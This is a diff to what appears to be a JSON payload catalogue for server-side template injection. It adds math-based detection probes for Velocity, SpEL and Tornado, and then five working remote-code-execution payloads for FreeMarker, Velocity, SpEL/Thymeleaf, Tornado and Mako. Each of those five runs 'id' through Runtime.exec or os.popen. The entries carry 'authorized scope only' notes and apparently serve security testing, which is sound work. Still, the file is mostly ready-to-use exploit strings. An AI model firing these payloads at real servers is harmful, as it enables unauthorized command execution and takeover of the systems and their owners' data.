@@ -78,5 +78,85 @@
     "encoding": "none",
     "expected_signal": "49 and 7777777 both rendered",
     "verify": "paired probes confirm template evaluation"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string (detection)",
+    "tech": "velocity",
+    "waf": "none",
+    "payload": "#set($x = 7 * 7)$x",
+    "encoding": "none",
+    "expected_signal": "49 in response identifies Velocity family before any RCE attempt",
+    "verify": "detection only; do not escalate on math alone"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string (detection)",
+    "tech": "spel",
+    "waf": "none",
+    "payload": "__${7*7}__",
+    "encoding": "none",
+    "expected_signal": "49 identifies Thymeleaf/SpEL preprocessing family",
+    "verify": "detection only; do not escalate on math alone"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string (detection)",
+    "tech": "tornado",
+    "waf": "none",
+    "payload": "{{7*7}}",
+    "encoding": "none",
+    "expected_signal": "49 plus Tornado error dialect identifies Tornado templates",
+    "verify": "detection only; distinguish from Jinja2 by error shape"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string",
+    "tech": "freemarker",
+    "waf": "none",
+    "payload": "<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex('id')}",
+    "encoding": "none",
+    "expected_signal": "command output in response (engine-specific RCE after fingerprint)",
+    "verify": "confirm with benign echo marker first; authorized scope only"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string",
+    "tech": "velocity",
+    "waf": "none",
+    "payload": "#set($s='')#set($c=$s.getClass().forName('java.lang.Runtime'))#set($m=$c.getMethod('exec',$s.getClass().forName('java.lang.String')))#set($i=$m.invoke($c.getRuntime(),'id'))$i.waitFor()",
+    "encoding": "none",
+    "expected_signal": "command executes if Velocity tools/ClassUtils available",
+    "verify": "confirm with benign echo marker first; authorized scope only"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string",
+    "tech": "spel",
+    "waf": "none",
+    "payload": "__${T(java.lang.Runtime).getRuntime().exec('id')}__",
+    "encoding": "none",
+    "expected_signal": "command output via SpEL T() if Thymeleaf preprocessing applies",
+    "verify": "confirm with benign echo marker first; authorized scope only"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string",
+    "tech": "tornado",
+    "waf": "none",
+    "payload": "{% import os %}{{os.popen('id').read()}}",
+    "encoding": "none",
+    "expected_signal": "command output in Tornado templates",
+    "verify": "confirm with benign echo marker first; authorized scope only"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "server template string",
+    "tech": "mako",
+    "waf": "none",
+    "payload": "${__import__('os').popen('id').read()}",
+    "encoding": "none",
+    "expected_signal": "command output in Mako templates",
+    "verify": "confirm with benign echo marker first; authorized scope only"
   }
 ]
